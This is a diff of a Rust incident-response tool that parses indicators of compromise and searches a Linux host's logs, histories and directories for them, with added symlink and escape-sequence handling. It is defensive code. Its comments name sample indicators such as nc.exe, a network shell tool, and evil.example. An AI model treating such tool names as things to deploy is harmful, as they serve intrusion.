@@ -24,12 +24,14 @@
 //! Finding nothing means that these indicators weren't found in these places, not that the machine is
 //! clean: an attacker changes an address or one byte of a file in a minute (the Pyramid of Pain).
 
+use std::borrow::Cow;
 use std::collections::{BTreeMap, BTreeSet, HashMap, HashSet, VecDeque};
+use std::ffi::OsString;
 use std::io::{self, Read};
 use std::net::IpAddr;
 use std::os::unix::ffi::OsStrExt;
 use std::os::unix::fs::MetadataExt;
-use std::path::{Path, PathBuf};
+use std::path::{Component, Path, PathBuf};
 use std::sync::atomic::{AtomicU64, AtomicUsize, Ordering};
 use std::sync::{LazyLock, Mutex};
 
@@ -194,6 +196,7 @@ const OTHER_SUM: &str = "only MD5, SHA-1 and SHA-256 are compared";
 const NUMBERS: &str = "a version, a section or an address: write it with a port or on a line of its own to look for one";
 const NOBODY_S: &str = "no address that anybody has: the name of a disk, or a part of a program";
 const MAYBE_A_SITE: &str = "a site, a name in a program or the end of a sentence: write it on a line of its own to look for a site";
+const MAYBE_A_FILE: &str = "a file, or a part of a program: write it on a line of its own to look for a file";
 const NOT_ASCII: &str = "logs write a name with letters of its own in another way: look for its form that starts with xn-- too";
 const A_MAIL: &str = "a mail address or a login: give the part behind the @ to look for a site";
 const NOTHING: &str = "no checksum, address, site or file name with an ending: give the whole path to look for a file";
@@ -202,9 +205,11 @@ const COMMENT: &str = "in a comment, a line that starts with #";
 const A_RANGE: &str = "a range: only the addresses that stand in it are looked for, write it as a network, 203.0.113.0/24";
 const RELATIVE: &str = "a path without its start: write the file's name on a line of its own to look for it";
 
-/// The ways to write an address so that nobody clicks it, each as [.], [:], a slash or an @.
+/// The ways to write an address so that nobody clicks it, each as [.], [:], a slash or an @; and the cells and the
+/// code of HTML as those of Markdown.
 const DEFANGED: &[(&str, &str)] = &[
     ("\\[", "["), ("\\]", "]"), ("\\.", "[.]"), ("\\/", "/"), ("(.)", "[.]"), ("{.}", "[.]"), ("<.>", "[.]"), ("(dot)", "[.]"), ("(DOT)", "[.]"), ("[dot]", "[.]"), ("[DOT]", "[.]"), ("{dot}", "[.]"), (" [.] ", "[.]"),
+    ("<td>", "|"), ("</td>", "|"), ("<tr>", "|"), ("</tr>", "|"), ("<li>", "|"), ("</li>", "|"), ("<br>", "|"), ("<br/>", "|"), ("<code>", "`"), ("</code>", "`"),
     ("(:)", "[:]"), ("[://]", "[:]//"), ("(://)", "[:]//"), ("[:/]", "[:]/"), ("[/]", "/"), ("[//]", "//"), ("(at)", "@"), ("[at]", "@"), ("[AT]", "@"), ("[@]", "@"),
 ];
 /// A longer word is no address and no path (PATH_MAX).
@@ -212,8 +217,10 @@ const LONGEST: usize = 4096;
 
 /// Stands for a space that doesn't end a word, as in /tmp/my\ job (a private character, which no text has).
 const KEPT_SPACE: char = '\u{e000}';
-/// What a text puts around a word that it means literally. Not the marks of code (`subprocess.run`).
+/// What a text puts around a word that it means literally.
 const QUOTES: &[char] = &['"', '\'', '\u{201c}', '\u{201d}', '\u{201e}', '\u{2018}', '\u{2019}', '\u{ab}', '\u{bb}'];
+/// Stands for \" in JSON: another one than those around the value.
+const QUOTE_IN_TEXT: char = '\u{201c}';
 
 /// The indicators in a text, each once. Lines that start with # are comments. What only looks like one is
 /// left out by name, and so is what stands in a comment: a word that is dropped without a word would read as
@@ -223,15 +230,17 @@ pub fn parse(text: &str) -> Wanted {
     let mut comments = Wanted::default();
     let only = text.split_whitespace().nth(1).is_none();
     for line in text.lines() {
-        // invisible characters, which a web page or a PDF leaves in what is copied from it, go; control
-        // characters end a word, so that none is ever printed
-        let line: String = unescaped(line).chars().filter(|c| !matches!(c, '\u{ad}' | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2069}' | '\u{feff}')).collect();
-        if line.trim_start().starts_with('#') { comments.line(line, false) } else { out.line(line, only) }
+        for line in readings(line) {
+            // invisible characters, which a web page or a PDF leaves in what is copied from it, go; control
+            // characters end a word, so that none is ever printed
+            let line: String = line.chars().filter(|c| !matches!(c, '\u{ad}' | '\u{200b}'..='\u{200f}' | '\u{202a}'..='\u{202e}' | '\u{2060}'..='\u{2069}' | '\u{feff}')).collect();
+            if line.trim_start().starts_with('#') { comments.line(line, false) } else { out.line(line, only) }
+        }
     }
-    if !comments.list.is_empty() {
-        let taken: HashSet<String> = out.list.iter().map(|i| i.value.clone()).collect();
-        comments.list.into_iter().filter(|i| !taken.contains(&i.value)).for_each(|i| out.leave(i.value, COMMENT));
-    }
+    comments.list.into_iter().for_each(|i| out.leave(i.value, COMMENT));
+    // what one sentence leaves out can stand on a line of its own elsewhere
+    let taken: HashSet<String> = out.list.iter().map(|i| i.value.to_lowercase()).collect();
+    out.ordinary.retain(|w, why| why == NOT_ASCII || !taken.contains(&w.to_lowercase()));
     out
 }
 
@@ -252,16 +261,35 @@ pub fn typed(args: &[&str]) -> Wanted {
     out
 }
 
-/// A line of JSON as the text it stands for: \n ends a word there, and \u002e is a dot. Any other line stays
-/// as it is, as nc.exe is the name in "C:\Temp\nc.exe".
-fn unescaped(l: &str) -> std::borrow::Cow<'_, str> {
+/// The ways to read a line. One of JSON is the text it stands for; one with a path of Windows, "D:\backup\nc.exe",
+/// stands as it is, as nc.exe is the name. Where that isn't certain it is read both ways.
+fn readings(l: &str) -> Vec<Cow<'_, str>> {
     if !l.contains('\\') || !l.contains('"') {
-        return l.into();
+        return vec![l.into()];
     }
+    let json = l.trim_start().starts_with(['{', '[']) || l.contains("\":") || l.contains("\" :");
+    // D:\backup and %TEMP%\x.exe, where JSON writes D:\\backup
+    let path = l.match_indices('\\').any(|(i, _)| {
+        let mut before = l[..i].chars().rev();
+        let starts = match before.next() {
+            Some('%') => true,
+            Some(':') => before.next().is_some_and(|c| c.is_ascii_alphabetic()) && !before.next().is_some_and(char::is_alphanumeric),
+            _ => false,
+        };
+        starts && !l[i + 1..].starts_with('\\')
+    });
+    let (as_it_is, text) = (!json || path, json || !path);
+    as_it_is.then(|| l.into()).into_iter().chain(text.then(|| unescaped(l))).collect()
+}
+
+/// A line of JSON as the text it stands for: \n ends a word there, \u002e is a dot, and a quote is one of the
+/// text's own, not the end of the value. A line with something else behind a backslash stays as it is.
+fn unescaped(l: &str) -> Cow<'_, str> {
     let (mut out, mut c) = (String::with_capacity(l.len()), l.chars());
     while let Some(x) = c.next() {
         out.push(match (x, if x == '\\' { c.next() } else { None }) {
-            ('\\', Some(e @ ('"' | '\\' | '/'))) => e,
+            ('\\', Some('"')) => QUOTE_IN_TEXT,
+            ('\\', Some(e @ ('\\' | '/'))) => e,
             ('\\', Some('b' | 'f' | 'n' | 'r' | 't')) => ' ',
             ('\\', Some('u')) => match c.as_str().get(..4).map(|h| u32::from_str_radix(h, 16)) {
                 Some(Ok(n)) => {
@@ -289,13 +317,45 @@ fn spaced_paths(line: &str) -> Vec<&str> {
     quoted.chain([line.trim()].into_iter().filter(|l| !l.contains(QUOTES) && !l.contains(['|', ',', ';', '\t', '>', '<']))).filter(is_one).collect()
 }
 
-/// Whether a word stands by itself between what is before and behind it in its line: in quotes, or in a cell of
-/// a table (between bars or tabs, or commas without a space behind them) or of a `list`.
+/// Whether a word stands by itself between what is before and behind it in its line, the marks of code, of bold
+/// text and quotes around it aside: on the line, up to a comment, or in a cell of a table (between bars or tabs,
+/// or commas without a space behind them) or of a `list`.
 fn by_itself(before: &str, behind: &str, list: bool) -> bool {
-    let (l, r) = (before.trim_end_matches(' '), behind.trim_start_matches(' '));
-    before.ends_with(QUOTES) && behind.starts_with(QUOTES)
-        || (l.is_empty() || l.ends_with(['|', '\t']) || l.ends_with([',', ';']) && (list || l == before))
-            && (r.is_empty() || r.starts_with(['|', '\t']) || r.strip_prefix([',', ';']).is_some_and(|r| list || !r.starts_with(' ')))
+    let marks = |c: char| "`* ".contains(c) || QUOTES.contains(&c) || list && "[]{}".contains(c);
+    let (l, r) = (before.trim_end_matches(marks), behind.trim_start_matches(marks));
+    let close = |marks: &str, next: &str| list || marks.chars().all(|c| QUOTES.contains(&c)) && !next.starts_with(' ');
+    (matches!(l, "" | "-" | "+") || l.ends_with(['|', '\t']) || l.ends_with([',', ';']) && close(&before[l.len()..], ""))
+        && (r.is_empty() || r.starts_with(['|', '\t', '#']) || r.strip_prefix([',', ';']).is_some_and(|next| close(&behind[..behind.len() - r.len()], next)))
+}
+
+/// How a list of quoted values starts.
+const ARRAYS: &[&str] = &["[", " in (", " IN ("];
+
+/// Whether a word is the value of a key, as JSON ("name": "x"), a rule or a pattern (file:name = 'x', content:"x")
+/// and a line of YAML or of settings (name: x) have it, or one of an `array` of them (["x", "y"]). A quoted word
+/// in a sentence is none: there a quote says that a word is meant literally, as "access.log".
+fn is_value(before: &str, behind: &str, array: bool) -> bool {
+    let (mut front, mut back) = (before.chars(), behind.chars());
+    let quote = front.next_back().filter(|q| QUOTES.contains(q) && back.next().is_some_and(|b| QUOTES.contains(&b)));
+    let (before, behind) = if quote.is_some() { (front.as_str(), back.as_str()) } else { (before, behind) };
+    let (l, r) = (before.trim_end(), behind.trim_start());
+    let ends = r.is_empty() || r.starts_with('#');
+    // the only key of a line is one word, in small letters where nothing else says that it is one ("Note:
+    // nginx.conf"), and a short one, so that a line without a space costs nothing
+    let key = |k: &str| {
+        let k = k.trim_matches(|c: char| "-*` ".contains(c) || QUOTES.contains(&c));
+        (1..=64).contains(&k.len()) && !k.contains(char::is_whitespace) && (!k.starts_with(char::is_uppercase) || is_label(k) || is_one_of(FILE_LABELS, k))
+    };
+    if ends && l.trim_end_matches('*').strip_suffix([':', '=']).is_some_and(key) {
+        return true;
+    }
+    let Some(q) = quote else { return false };
+    let next = |r: &str| r.trim_start().is_empty() || r.trim_start().starts_with(q);
+    // (a key of JSON has the same quotes as its value; those of a text in it are others)
+    ["=", " LIKE", " MATCHES"].iter().any(|o| l.ends_with(o))
+        || before.ends_with(':')
+        || l.strip_suffix(':').is_some_and(|k| k.trim_end().ends_with(q)) && (ends || r.starts_with([',', '}', ']']))
+        || array && (ARRAYS.iter().any(|a| l.ends_with(a)) || l.strip_suffix(',').is_some_and(|l| l.trim_end().ends_with(q))) && (r.starts_with([']', ')']) || r.strip_prefix(',').is_some_and(next))
 }
 
 /// A word without the marks of notes behind it: evil.example[1], 203.0.113.9[2][a].
@@ -326,7 +386,7 @@ const VERSION: &[&str] = &["version", "versions", "ver", "v", "release", "build"
 /// The words that say of the one behind them that it is an address or a site.
 const LABELS: &[&str] = &["domain", "domains", "fqdn", "host", "hosts", "hostname", "hostnames", "site", "sites", "server", "servers", "url", "urls", "ip", "ips", "ipv4", "ipv6", "address", "addresses", "addr", "dst", "src", "c2", "c2s", "c&c", "cnc"];
 
-/// And those that say it of a file, with a colon behind them.
+/// And those that say it of a file.
 const FILE_LABELS: &[&str] = &["file", "files", "filename", "filenames"];
 /// What can stand for the number of a port.
 const SERVICES: &[&str] = &["http", "https", "ssh", "telnet", "ftp", "smtp", "smtps", "imap", "imaps", "dns", "domain", "ldap", "ldaps", "irc", "rdp", "tcp", "udp", "any"];
@@ -344,12 +404,16 @@ fn is_label(w: &str) -> bool {
 struct How {
     /// Its dots are in brackets.
     sure: bool,
-    /// It stands by itself: on its line, in its cell, between quotes.
+    /// It stands by itself: on its line, in its cell, as the value of a key.
     alone: bool,
     /// The text has nothing else: somebody typed it.
     only: bool,
+    /// It stands in quotes, in the marks of code or behind a colon, where a name isn't dropped without a word.
+    meant: bool,
     /// It comes after "domain", "ip" or the like.
     named: bool,
+    /// And after "file", whatever its ending.
+    file: bool,
     /// It comes after "version" or the like.
     version: bool,
     /// http:// or another scheme is in front of it.
@@ -366,8 +430,8 @@ impl Wanted {
         self.list.insert(Indicator { kind, value: value.into() });
     }
 
-    fn leave(&mut self, word: impl Into<String>, why: &str) {
-        self.ordinary.insert(word.into(), why.into());
+    fn leave(&mut self, word: impl AsRef<str>, why: &str) {
+        self.ordinary.insert(crate::util::ellipsize(word.as_ref(), 120), why.into());
     }
 
     fn add_all(&mut self, other: Wanted) {
@@ -385,17 +449,25 @@ impl Wanted {
                 }
             }
         }
-        spaced_paths(&line).into_iter().for_each(|p| self.path(p, How { alone: true, ..How::default() }));
+        let line = line.trim();
+        spaced_paths(line).into_iter().for_each(|p| self.path(p, How { alone: true, ..How::default() }));
         let apart = |c: char| c.is_whitespace() || c.is_control() || ",;<>|`()\\\u{2013}\u{2014}\u{2026}\u{2022}".contains(c) || QUOTES.contains(&c);
         // (a dash or a number in front makes it no less a line of its own)
         let says = |w: &&str| w.chars().filter(|c| c.is_alphanumeric()).nth(1).is_some();
-        let one = line.split(apart).filter(says).nth(1).is_none();
+        let number = |w: &str| w.trim_end_matches(['.', ':']).bytes().all(|b| b.is_ascii_digit());
+        let one = line.split(apart).filter(|w| says(w) && !number(w)).nth(1).is_none();
         // "evil.example, evil.run; 5.2.3.4" is a list, and a sentence has more than a word between two commas
-        let list = line.split([',', ';']).all(|part| part.split(apart).filter(|w| says(w) && !is_label(w)).nth(1).is_none());
+        let list = line.split([',', ';']).all(|part| part.split(apart).filter(|w| says(w) && !is_label(w) && !is_one_of(FILE_LABELS, w)).nth(1).is_none());
+        let array = ARRAYS.iter().any(|a| line.match_indices(a).any(|(i, _)| line[i + a.len()..].trim_start().starts_with(QUOTES)));
         let mut before = "";
         for w in line.split(apart).filter(|w| !w.is_empty()) {
             let at = w.as_ptr() as usize - line.as_ptr() as usize;
-            let alone = one || by_itself(&line[..at], &line[at + w.len()..], list) || before.ends_with(':') && is_one_of(FILE_LABELS, before);
+            let (front, behind) = (&line[..at], &line[at + w.len()..]);
+            // ("host.name": in JSON is a name of its own)
+            let key = behind.strip_prefix(QUOTES).is_some_and(|r| r.trim_start().starts_with(':'));
+            let mark = |c: char| c == '`' || QUOTES.contains(&c);
+            let meant = !key && (front.ends_with(mark) && behind.starts_with(mark) || before.ends_with(':'));
+            let alone = !key && (one || by_itself(front, behind, list) || is_value(front, behind, array));
             let bare = without_marks(w);
             // in brackets: whoever wrote it says that it is an address
             let part = |i: usize| bare[i + 2..].starts_with(|c: char| c.is_ascii_alphanumeric());
@@ -410,11 +482,12 @@ impl Wanted {
             if colons {
                 plain = plain.replace("[::]", "::");
             }
-            let how = How { sure, alone, only, version: is_one_of(VERSION, before), named: is_label(before), ..How::default() };
+            let how = How { sure, alone, only, meant, file: !key && is_one_of(FILE_LABELS, before), version: is_one_of(VERSION, before), named: !key && is_label(before), ..How::default() };
             let mut here = Wanted::default();
             let word = unwrapped(&plain);
             here.word(word, how);
-            if here.list.is_empty() && here.ordinary.is_empty() && (one && says(&word) || sure && word.contains(['.', ':'])) {
+            // (a heading, or a line of a file in base64, isn't what somebody wants to be told of)
+            if here.list.is_empty() && here.ordinary.is_empty() && (only && says(&word) || sure && word.contains(['.', ':'])) {
                 here.leave(word, NOTHING);
             }
             self.add_all(here);
@@ -428,7 +501,7 @@ impl Wanted {
     fn word(&mut self, word: &str, mut how: How) {
         let mut w = word;
         if w.len() > LONGEST {
-            return self.leave(crate::util::ellipsize(w, 60), TOO_LONG);
+            return self.leave(w, TOO_LONG);
         }
         if let Some((scheme, rest)) = w.split_once("://") {
             if !rest.starts_with('/') {
@@ -692,7 +765,7 @@ impl Wanted {
             let taken = match ordinary {
                 Some(MANY_HAVE_IT) => how.sure || how.only,
                 Some(_) => how.sure || how.alone || how.named && top,
-                None => FILES.contains(&end) || how.alone && !top && letters(stem) && letters(end) && end.bytes().all(|b| b.is_ascii_alphanumeric()),
+                None => FILES.contains(&end) || (how.alone || how.file) && !top && letters(stem) && letters(end) && end.bytes().all(|b| b.is_ascii_alphanumeric()),
             };
             if taken {
                 self.add(Kind::Name, h);
@@ -702,6 +775,9 @@ impl Wanted {
                 }
             } else if let Some(why) = ordinary {
                 self.leave(h, why);
+                return false;
+            } else if how.meant && !top && letters(stem) && letters(end) {
+                self.leave(h, MAYBE_A_FILE);
                 return false;
             }
         }
@@ -834,17 +910,18 @@ fn escaped(before: &[u8]) -> bool {
     before.last_chunk::<3>().is_some_and(|b| b[0] == b'%' && hex(&b[1..])) || before.last_chunk::<4>().is_some_and(|b| b.starts_with(b"\\x") && hex(&b[2..]))
 }
 
-/// A line without the colours a program gave it (ESC [32m): the last letter of one would be the first of the
-/// word behind it.
-fn without_colours(l: &str) -> std::borrow::Cow<'_, str> {
-    if !l.contains("\x1b[") {
+/// A line without what tells a terminal something: a colour (ESC [32m), a deleted line (ESC [K), another font
+/// (ESC ( B). The last letter of each would be the first of the word behind it.
+fn without_sequences(l: &str) -> Cow<'_, str> {
+    if !l.contains('\x1b') {
         return l.into();
     }
-    let mut parts = l.split("\x1b[");
+    let mut parts = l.split('\x1b');
     let mut out = parts.next().unwrap_or("").to_string();
     for p in parts {
-        let end = p.trim_start_matches(|c: char| c.is_ascii_digit() || c == ';' || c == ':');
-        out.push_str(end.strip_prefix('m').unwrap_or(p));
+        let (rest, first) = p.strip_prefix('[').map_or((p, '0'), |p| (p.trim_start_matches(|c| ('0'..='?').contains(&c)), '@'));
+        let mut rest = rest.trim_start_matches(|c| (' '..='/').contains(&c)).chars();
+        out.push_str(if rest.next().is_some_and(|c| (first..='~').contains(&c)) { rest.as_str() } else { p });
     }
     out.into()
 }
@@ -855,7 +932,7 @@ fn without_colours(l: &str) -> std::borrow::Cow<'_, str> {
 /// (::ffff:203.0.113.9) is the IPv4 address.
 fn addresses(l: &str) -> Vec<IpAddr> {
     let mut out: Vec<IpAddr> = Vec::new();
-    let mut l = std::borrow::Cow::from(l);
+    let mut l = Cow::from(l);
     if l.contains(['%', '\\']) {
         // (%2F203.0.113.9)
         let mut b = l.as_bytes().to_vec();
@@ -970,6 +1047,8 @@ struct Texts {
     networks: Vec<(Network, usize)>,
     /// One of them has no four bytes that always stand in it (10.64.0.0/10): only reading the lines says.
     any: bool,
+    /// The homes of this machine.
+    homes: Vec<String>,
 }
 
 /// Four bytes, upper and lower case taken alike, as a number below 65536.
@@ -979,12 +1058,12 @@ fn key(four: &[u8]) -> usize {
 }
 
 impl Texts {
-    fn of(list: Vec<Indicator>) -> Texts {
-        let mut t = Texts { list, by: Vec::new(), some: [0; 1024], step: 1, ips: HashMap::new(), networks: Vec::new(), any: false };
+    fn of(list: Vec<Indicator>, homes: Vec<String>) -> Texts {
+        let mut t = Texts { list, by: Vec::new(), some: [0; 1024], step: 1, ips: HashMap::new(), networks: Vec::new(), any: false, homes };
         t.by.resize_with(1 << 16, Vec::new);
         let mut needles = Vec::new();
         for (of, i) in t.list.iter().enumerate() {
-            // (~/x/y stands in a text as /home/al/x/y, $HOME/x/y and so on)
+            // (~/x/y stands in a text as /home/al/x/y, $HOME/x/y and so on: what is in front is looked at then)
             let mut text = i.value.strip_prefix('~').unwrap_or(&i.value).to_ascii_lowercase();
             let ip = i.value.parse::<IpAddr>().ok().filter(|_| i.kind == Kind::Ip);
             t.ips.extend(ip.map(|a| (a, of)));
@@ -1035,9 +1114,28 @@ impl Texts {
         self.any || self.all_in(hay).next().is_some()
     }
 
-    /// Which ones a line holds, each once.
+    /// Whether what stands in front of a path is a home: ~, ~al, $HOME, systemd's %h, /root, /home/al, or one of
+    /// this machine.
+    fn home_in(&self, before: &str) -> bool {
+        let part = |c: char| c.is_alphanumeric() || "-_.".contains(c);
+        // ("$HOME"/x)
+        let before = before.trim_end_matches(['"', '\'']);
+        let above = before.trim_end_matches(part);
+        above.ends_with('~') || above.len() < before.len() && above.ends_with("/home/") || ["$HOME", "${HOME}", "%h"].iter().any(|h| before.ends_with(h))
+            || ["/root"].into_iter().chain(self.homes.iter().map(String::as_str)).any(|h| before.strip_suffix(h).is_some_and(|b| !b.ends_with(part)))
+    }
+
+    /// Which ones a line holds, each once: as it stands, and as a terminal shows it.
     fn in_line(&self, l: &str) -> Vec<&Indicator> {
-        let mut found: BTreeSet<usize> = BTreeSet::new();
+        let mut found = BTreeSet::new();
+        self.in_words(l, &mut found);
+        if l.contains('\x1b') {
+            self.in_words(&without_sequences(l), &mut found);
+        }
+        found.into_iter().map(|i| &self.list[i]).collect()
+    }
+
+    fn in_words(&self, l: &str, found: &mut BTreeSet<usize>) {
         let ips = if self.nets() { addresses(l) } else { Vec::new() };
         for ip in ips {
             found.extend(self.ips.get(&ip));
@@ -1046,7 +1144,7 @@ impl Texts {
         let part = |c: char| c.is_ascii_alphanumeric() || c == '-' || c == '_';
         for (of, from, to) in self.all_in(l.as_bytes()) {
             let (Some(before), Some(after)) = (l.get(..from), l.get(to..)) else { continue };
-            let starts = !before.ends_with(part) || escaped(before.as_bytes()) || self.list[of].value.starts_with('~');
+            let starts = if self.list[of].value.starts_with('~') { self.home_in(before) } else { !before.ends_with(part) || escaped(before.as_bytes()) };
             let whole = match self.list[of].kind {
                 // evil.example is in x.evil.example, not in notevil.example or evil.example.org
                 Kind::Domain | Kind::Name | Kind::Path => starts && !after.starts_with(part) && !after.strip_prefix('.').is_some_and(|r| r.starts_with(|c: char| c.is_ascii_alphanumeric())),
@@ -1059,7 +1157,6 @@ impl Texts {
                 found.insert(of);
             }
         }
-        found.into_iter().map(|i| &self.list[i]).collect()
     }
 }
 
@@ -1104,6 +1201,12 @@ const BYTES: u64 = if cfg!(test) { 1 << 20 } else { 8 << 30 };
 const OF_PACKAGES: &[&str] = &["/usr/lib", "/usr/share"];
 /// The homes together have those of four places, and each an equal part, but never fewer names than this.
 const HOME_NAMES: usize = NAMES / 30;
+/// So many links are followed in a place where anybody can make them, two and a half times as many elsewhere.
+const LINKS: usize = if cfg!(test) { 40 } else { 2000 };
+/// The most names that are asked for on the way behind one, those of further links counted, and the longest path
+/// and target on it.
+const ON_THE_WAY: usize = 40;
+const WAY: usize = 1024;
 /// The largest file hashed: a longer one is no program, and is named as left out.
 const FILE_MAX: u64 = 1 << 30;
 /// The longest text read that isn't a log: a longer one is data, and is named as left out.
@@ -1126,15 +1229,19 @@ struct Missed {
     unread: (usize, String),
     /// Texts longer than [`TEXT_MAX`].
     long: (usize, String),
-    /// Links that anybody can make and that lead out of every place.
+    /// Links that lead out of every place where anybody can make them, and those that are too long to follow.
     links: (usize, String),
 }
 
 impl Missed {
-    /// Something that couldn't be read. What isn't there, or has gone since it was listed, is nothing to look
-    /// at.
+    /// What isn't there, or has gone since it was listed, is nothing to look at.
+    fn is_gone(e: &io::Error) -> bool {
+        matches!(e.raw_os_error(), Some(libc::ENOENT | libc::ENOTDIR | libc::ESRCH))
+    }
+
+    /// Something that couldn't be read.
     fn unread(&mut self, what: String, e: &io::Error) {
-        if !matches!(e.raw_os_error(), Some(libc::ENOENT | libc::ENOTDIR | libc::ESRCH)) {
+        if !Missed::is_gone(e) {
             Missed::one(&mut self.unread, || format!("{what}: {}", crate::util::plain_io(&e.to_string())));
         }
     }
@@ -1151,7 +1258,7 @@ impl Missed {
         let kinds = [
             (self.unread, "", "files and directories that couldn't be read"),
             (self.long, ": a text longer than 32 MiB outside /var/log", "texts longer than 32 MiB outside /var/log"),
-            (self.links, ": a link that isn't followed", "links in homes and temporary directories that aren't followed"),
+            (self.links, ": a link that isn't followed", "links that aren't followed"),
         ];
         let kinds = kinds.into_iter().filter(|((n, _), ..)| *n > 0).map(|((n, first), one, many)| if n == 1 { first + one } else { format!("{n} {many} (the first: {first})") });
         self.cut.into_iter().chain(kinds).collect()
@@ -1163,10 +1270,14 @@ struct Place {
     /// What the answer calls it.
     name: &'static str,
     dir: PathBuf,
+    /// The path it goes by, which can be a link to its directory, as /bin is.
+    path: PathBuf,
     look: Look,
     /// Where its links may lead: anybody can make links in a home or in /tmp.
     within: Option<PathBuf>,
     names: usize,
+    /// So many of them are followed.
+    links: usize,
     /// The bytes it had, and those that are left.
     most: u64,
     bytes: AtomicU64,
@@ -1180,24 +1291,44 @@ struct Entry {
     /// Its device and inode.
     id: (u64, u64),
     path: PathBuf,
-    /// For its text too.
+    /// For its checksums, and for its text.
+    sums: bool,
     text: bool,
+}
+
+/// What was looked at, by its device and inode, and whether that was for its text too.
+type Seen = HashMap<(u64, u64), bool>;
+
+/// What there still is to do with something that is come upon: whether its names and checksums weren't looked at
+/// yet, and whether its `text` wasn't, if it is wanted. A directory that was only searched for a name is searched
+/// again for a text, so that what is found of one indicator doesn't hang on the others.
+fn still(seen: &mut Seen, m: &std::fs::Metadata, text: bool) -> (bool, bool) {
+    let id = (m.dev(), m.ino());
+    let had = seen.get(&id).copied();
+    seen.insert(id, text || had == Some(true));
+    (had.is_none(), text && had != Some(true))
 }
 
 impl Place {
     /// The place `dir`, with one of `part` equal parts of a share.
     fn new(name: &'static str, dir: PathBuf, look: Look, part: usize, within: Option<PathBuf>) -> Place {
         let most = BYTES / part as u64;
-        Place { name, dir, look, within, names: (NAMES / part).max(HOME_NAMES), most, bytes: AtomicU64::new(most), over: AtomicUsize::new(0) }
+        let links = if within.is_some() { LINKS } else { 5 * LINKS / 2 };
+        Place { name, path: dir.clone(), dir, look, within, names: (NAMES / part).max(HOME_NAMES), links, most, bytes: AtomicU64::new(most), over: AtomicUsize::new(0) }
     }
 
-    /// Whether a file of it is read for its text.
-    fn has_text(&self, p: &Path) -> bool {
+    /// Whether files in this directory of it are read for their text.
+    fn has_texts(&self, dir: &Path) -> bool {
         match self.look {
             Look::Both | Look::Logs => true,
-            Look::Home => p.parent() == Some(&self.dir) && p.file_name().is_some_and(|n| n.as_bytes().starts_with(b".")),
+            Look::Home => dir == self.dir,
             Look::Programs | Look::Top => false,
         }
+    }
+
+    /// Whether this one is, of those in such a directory.
+    fn is_text(&self, p: &Path) -> bool {
+        self.look != Look::Home || p.file_name().is_some_and(|n| n.as_bytes().starts_with(b"."))
     }
 
     /// Take `n` bytes from its share, if it has them.
@@ -1245,6 +1376,7 @@ fn places(root: &Root, homes: &[PathBuf]) -> (Vec<Place>, Vec<(PathBuf, Option<P
             let within = ANYBODY_S.contains(name).then(|| dir.clone());
             let mut p = Place::new(name, dir, *look, 1, within);
             p.names *= if OF_PACKAGES.contains(name) { 4 } else { 1 };
+            p.path = root.p(name);
             v.push(p);
         }
     }
@@ -1253,11 +1385,57 @@ fn places(root: &Root, homes: &[PathBuf]) -> (Vec<Place>, Vec<(PathBuf, Option<P
 
 /// What is behind a name, the links on the way followed; not the whole system, nor what the kernel makes up.
 fn real(root: &Root, p: &Path) -> Option<PathBuf> {
-    let at = std::fs::canonicalize(p).ok()?;
+    in_system(root, &std::fs::canonicalize(p).ok()?)
+}
+
+/// A path without a link in it, unless it is the whole system or what the kernel makes up.
+fn in_system(root: &Root, at: &Path) -> Option<PathBuf> {
     let base = std::fs::canonicalize(&root.0).ok()?;
     let part = at.strip_prefix(&base).ok()?;
     let whole = part.as_os_str().is_empty() || ["proc", "sys"].iter().any(|d| part.starts_with(d));
     (!whole).then(|| root.0.join(part))
+}
+
+/// Where `path` leads to from a directory `at` without a link in its own path. Whoever makes a link chooses how
+/// long it takes to follow (40 links of 4 KB, one behind the other, are allowed), so this goes name by name, and
+/// for so many ([`ON_THE_WAY`]) only: more is the error ELOOP, and so is a path that is longer than any real one
+/// ([`WAY`]). A link that leads back to itself leads nowhere.
+pub(super) fn follow(mut at: PathBuf, path: &Path) -> io::Result<PathBuf> {
+    let names = |p: &Path| -> Vec<OsString> {
+        p.components().rev().filter_map(|c| match c {
+            Component::Normal(n) => Some(n.into()),
+            Component::ParentDir => Some("..".into()),
+            _ => None,
+        }).collect()
+    };
+    let (mut todo, mut left, mut passed) = (names(path), ON_THE_WAY, Vec::new());
+    while let Some(name) = todo.pop() {
+        if name == ".." {
+            at.pop();
+            continue;
+        }
+        at.push(name);
+        if left == 0 || at.as_os_str().len() > WAY {
+            return Err(io::Error::from_raw_os_error(libc::ELOOP));
+        }
+        left -= 1;
+        let to = match std::fs::read_link(&at) {
+            Ok(to) if to.as_os_str().len() > WAY => return Err(io::Error::from_raw_os_error(libc::ELOOP)),
+            Ok(to) => to,
+            // (not a link)
+            Err(e) if e.raw_os_error() == Some(libc::EINVAL) => continue,
+            Err(e) => return Err(e),
+        };
+        if todo.is_empty() {
+            if passed.contains(&at) {
+                return Err(io::Error::from_raw_os_error(libc::ENOENT));
+            }
+            passed.push(at.clone());
+        }
+        if to.is_absolute() { at = "/".into() } else { at.pop(); }
+        todo.extend(names(&to));
+    }
+    Ok(at)
 }
 
 /// [`real`], if it is a directory.
@@ -1433,6 +1611,8 @@ struct Lines<'s> {
     sql: bool,
     /// It holds passwords and nothing else, so no line of it is shown.
     passwords: bool,
+    /// It holds login records, which are no lines, and this is what is said of one.
+    logins: Option<String>,
     line: usize,
     searches: usize,
     /// The first line with each indicator, how many there are, and what stands in the first.
@@ -1444,7 +1624,13 @@ impl<'s> Lines<'s> {
         let name = p.file_name().unwrap_or_default().as_bytes();
         let history = name.windows(4).any(|w| w == b"hist") && search.homes.iter().any(|h| p.starts_with(h));
         let sql = history && [&b".mysql"[..], b".maria", b".psql", b".redis"].iter().any(|k| name.starts_with(k));
-        Lines { search, log: place.look == Look::Logs, history, sql, passwords: super::evidence::password_file(&shown(search.root, p)), line: 0, searches: 0, here: BTreeMap::new() }
+        let (log, at) = (place.look == Look::Logs, shown(search.root, p));
+        let logins = match () {
+            () if log && (name.starts_with(b"wtmp") || name.starts_with(b"btmp")) => Some(format!("a login record names it: `last -f {at}` shows who and when")),
+            () if log && name.starts_with(b"lastlog") => Some("a login record names it: `lastlog` shows who and when".into()),
+            () => None,
+        };
+        Lines { search, log, history, sql, passwords: super::evidence::password_file(&at), logins, line: 0, searches: 0, here: BTreeMap::new() }
     }
 
     fn block(&mut self, b: &[u8]) {
@@ -1483,9 +1669,14 @@ impl<'s> Lines<'s> {
 
     fn one(&mut self, at: usize, l: &str) {
         if self.search.texts.may_be_in(l.as_bytes()) {
